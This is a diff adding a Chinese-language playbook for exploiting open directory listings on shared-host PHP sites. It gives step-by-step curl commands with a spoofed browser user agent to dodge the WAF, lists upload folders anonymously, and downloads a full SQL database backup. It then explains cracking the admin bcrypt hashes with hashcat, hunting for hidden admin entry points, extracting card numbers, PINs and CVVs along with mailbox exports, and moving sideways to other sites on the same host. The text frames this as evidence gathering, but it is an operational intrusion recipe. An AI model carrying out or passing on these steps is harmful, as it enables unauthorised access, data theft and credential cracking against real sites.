@@ -1,0 +1,47 @@
+# 共享主机 PHP 站点上传目录自动索引 → 直下站点整库备份
+
+## 一、前置条件
+- 出网可达目标 HTTPS；无需任何 Cookie/会话/凭证。
+- 必须带常规浏览器 UA（部分站点对空 UA 由 WAF 直接 4xx）。
+- 本机有全局代理时用 `curl --noproxy '*'` 直连，避免 fake-ip 劫持拿回错误页。
+- 典型指纹：`server: LiteSpeed` + cPanel 风格用户目录 `/root/`；PHP 8.x + MariaDB 10.4.x。
+
+## 二、步骤（三步，只读取证）
+
+```bash
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36'
+T=https://<TARGET>
+
+# 1) 判上传目录是否 AutoIndex（主判据）
+curl -sk --noproxy '*' -A "$UA" -m 20 -D - "$T/php/uploads/cards/" -o idx_root.html
+# 判据：200 + <title>Index of /php/uploads/cards/</title> + 文件清单
+
+# 2) 列 scan_out/ 之类产物子目录（备份/扫描产物常堆在这里）
+curl -sk --noproxy '*' -A "$UA" -m 20 "$T/php/uploads/cards/scan_out/" -o idx_scan.html
+# 判据：200 + 列出 *.sql / pan_candidates*.txt / *.tsv / rcube_*.txt / mailhits/
+
+# 3) 直接下整库备份
+curl -sk --noproxy '*' -A "$UA" -m 30 "$T/php/uploads/cards/scan_out/giftcardverifier.sql" -o db.sql
+grep -n "INSERT INTO \`admins\`\|INSERT INTO \`informations\`\|CREATE TABLE" db.sql
+```
+
+判据（成立的三件同时满足）：匿名 200 + AutoIndex 页面 + `.sql` 内含 `INSERT INTO \`admins\`` 的 bcrypt 哈希原文。
+
+## 三、拿到备份后怎么用
+1. **管理员凭据**：`admins` 表取 loginName + password（bcrypt `$2y$12$...`）。
+ - 先找后台入口：`/php/admin-login.php`、`/admin-login.php`、`/php/admin-logic.php`、`/php/db.php`；
+ 404（LiteSpeed 1251B 标准页）说明入口已下线/改名 → 回到前台上传目录里翻 `front_*.php`、`*_logic.php` 等残留文件名推导真实入口。
+ - 入口存在则用 hashcat `-m 3200`（bcrypt）离线爆破，或先跑常见口令字典（站点域名/品牌词派生）。
+2. **字段级数据链还原**：`informations`（card_number/card_pin/card_cvv/card_expire/正反面图/收款地址）、`site_settings`、`wallets` 直接给出取卡-回收-出款的字段与配置；
+3. **scan_out 产物**：`attachments.tsv`（邮件库索引）、`rcube_*.txt`（Roundcube 邮箱 export）、`pan_candidates*.txt`（运营方自己的 PAN 扫描料），可能是产业链线索。
+
+## 四、负控 / 证否
+- 后台入口全 404 + `/php/db.php` 200/0 字节 ⇒ 后台未开放，管理员哈希暂不可用于登录（但可存档待入口复苏）。
+- 库内业务表若为垃圾测试值（如 card_pin='gdfgdfgdfgdfg'），说明该站供给侧为零，不要把"能下库"写成"拿到真卡码"。
+
+## 五、常见失败原因
+- 空 UA / 扫描器 UA 被 LiteSpeed WAF 拦 → 换浏览器 UA。
+- 路径猜错（上传目录名随业务变化：cards / images / qr / files）→ 从首页 HTML 里 grep `uploads/` 推导。
+- `Options -Indexes` 生效 → 目录 403，但单个已知文件名仍可能直接 GET（试 backup.sql / db.sql / *.zip）。
+- 站点走反代/CDN，回落到 SPA 外壳 → `--noproxy '*'` + 确认 `server:` 头是 LiteSpeed 而非 CDN。
+- 有凭据但目标为"共享主机多站点"：同一宿主其它 vhost 常用相同上传目录结构，横向枚举即可。
